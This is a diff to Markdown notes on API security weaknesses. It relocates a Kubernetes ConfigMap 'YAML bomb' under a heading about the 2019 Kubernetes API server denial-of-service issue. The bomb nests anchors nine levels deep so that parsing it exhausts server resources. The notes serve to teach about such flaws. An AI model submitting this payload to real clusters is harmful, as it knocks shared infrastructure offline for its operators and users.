@@ -43,24 +43,37 @@ Steps:
 Quite often, APIs do not impose any restrictions on the size or number of resources that can be requested by the client/user. Not only can this impact the API server performance, leading to Denial of Service (DoS), but also leaves the door open to authentication flaws such as brute force.
 
 ## [Kubernetes API server DoS (2019)](https://stackoverflow.com/questions/58129150/security-yaml-bomb-user-can-restart-kube-api-by-sending-configmap)
+`apiVersion: v1
+
+data:
+
+  a: &a ["web","web","web","web","web","web","web","web","web"]
+
+  b: &b [*a,*a,*a,*a,*a,*a,*a,*a,*a]
+
+  c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b]
+
+  d: &d [*c,*c,*c,*c,*c,*c,*c,*c,*c]
+
+  e: &e [*d,*d,*d,*d,*d,*d,*d,*d,*d]
+
+  f: &f [*e,*e,*e,*e,*e,*e,*e,*e,*e]
+
+  g: &g [*f,*f,*f,*f,*f,*f,*f,*f,*f]
+
+  h: &h [*g,*g,*g,*g,*g,*g,*g,*g,*g]
+
+  i: &i [*h,*h,*h,*h,*h,*h,*h,*h,*h]
+
+kind: ConfigMap
+
+metadata:
+
+  name: yaml-bomb
+
+  namespace: default`
 
 # API5:2019 Broken Function Level Authorization
-
-`apiVersion: v1
-data:
-  a: &a ["web","web","web","web","web","web","web","web","web"]
-  b: &b [*a,*a,*a,*a,*a,*a,*a,*a,*a]
-  c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b]
-  d: &d [*c,*c,*c,*c,*c,*c,*c,*c,*c]
-  e: &e [*d,*d,*d,*d,*d,*d,*d,*d,*d]
-  f: &f [*e,*e,*e,*e,*e,*e,*e,*e,*e]
-  g: &g [*f,*f,*f,*f,*f,*f,*f,*f,*f]
-  h: &h [*g,*g,*g,*g,*g,*g,*g,*g,*g]
-  i: &i [*h,*h,*h,*h,*h,*h,*h,*h,*h]
-kind: ConfigMap
-metadata:
-  name: yaml-bomb
-  namespace: default`
 
 Complex access control policies with different hierarchies, groups, and roles, and an unclear separation between administrative and regular functions, tend to lead to authorization flaws. By exploiting these issues, attackers gain access to other users’ resources and/or administrative functions.
 
